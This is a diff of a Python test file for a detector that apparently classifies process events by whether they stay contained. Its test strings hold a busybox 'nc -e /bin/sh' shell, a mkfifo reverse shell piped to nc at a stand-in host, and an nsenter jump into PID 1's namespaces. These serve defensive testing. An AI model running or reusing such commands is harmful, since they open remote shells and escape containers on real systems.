@@ -38,9 +38,7 @@ def _contained(binary: str, args: str) -> bool:
 def test_busybox_nc_handed_a_shell_is_not_a_pass() -> None:
     args = "nc -e /bin/sh 203.0.113.5 4444"
     assert "handed-shell" in _decides("/bin/busybox", args)
-    event = _notice(
-        **{"proc.name": "busybox", "proc.exepath": "/bin/busybox", "proc.cmdline": f"busybox {args}"}
-    )
+    event = _notice(**{"proc.name": "busybox", "proc.exepath": "/bin/busybox", "proc.cmdline": f"busybox {args}"})
     assert _web(_run([event]))["verdict"] != "contained"
 
 
@@ -98,17 +96,13 @@ def test_the_negative_control_an_interpreter_that_prints_stays_a_note() -> None:
 def test_nsenter_into_another_namespace_is_not_a_pass() -> None:
     args = "-t 1 -m -u -i -n /bin/bash"
     assert "nsenter" in _decides("/usr/bin/nsenter", args)
-    event = _notice(
-        **{"proc.name": "nsenter", "proc.exepath": "/usr/bin/nsenter", "proc.cmdline": f"nsenter {args}"}
-    )
+    event = _notice(**{"proc.name": "nsenter", "proc.exepath": "/usr/bin/nsenter", "proc.cmdline": f"nsenter {args}"})
     assert _web(_run([event]))["verdict"] != "contained"
 
 
 def test_the_negative_control_nsenter_help_stays_a_note() -> None:
     assert _contained("/usr/bin/nsenter", "--help")
-    event = _notice(
-        **{"proc.name": "nsenter", "proc.exepath": "/usr/bin/nsenter", "proc.cmdline": "nsenter --help"}
-    )
+    event = _notice(**{"proc.name": "nsenter", "proc.exepath": "/usr/bin/nsenter", "proc.cmdline": "nsenter --help"})
     assert _web(_run([event]))["verdict"] == "contained"
 
 
@@ -121,12 +115,12 @@ def test_ssh_reverse_tunnel_is_not_a_pass() -> None:
 
 
 def test_the_negative_control_ssh_to_a_host_stays_a_note() -> None:
-    assert _contained("/usr/bin/ssh", "-o StrictHostKeyChecking=no -p 22 git@example.invalid")
+    assert _contained("/usr/bin/ssh", "-o StrictHostKeyChecking=no -p 22 git@example.com")
     event = _notice(
         **{
             "proc.name": "ssh",
             "proc.exepath": "/usr/bin/ssh",
-            "proc.cmdline": "ssh -o StrictHostKeyChecking=no git@example.invalid",
+            "proc.cmdline": "ssh -o StrictHostKeyChecking=no git@example.com",
         }
     )
     assert _web(_run([event]))["verdict"] == "contained"
@@ -135,9 +129,7 @@ def test_the_negative_control_ssh_to_a_host_stays_a_note() -> None:
 def test_a_shell_piped_to_nc_is_not_a_pass() -> None:
     args = " -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.5 4444'"
     assert "pipe-shell" in _decides("/bin/sh", args)
-    event = _notice(
-        **{"proc.name": "sh", "proc.exepath": "/bin/sh", "proc.cmdline": f"sh{args}", "proc.tty": 0}
-    )
+    event = _notice(**{"proc.name": "sh", "proc.exepath": "/bin/sh", "proc.cmdline": f"sh{args}", "proc.tty": 0})
     assert _web(_run([event]))["verdict"] != "contained"
 
 
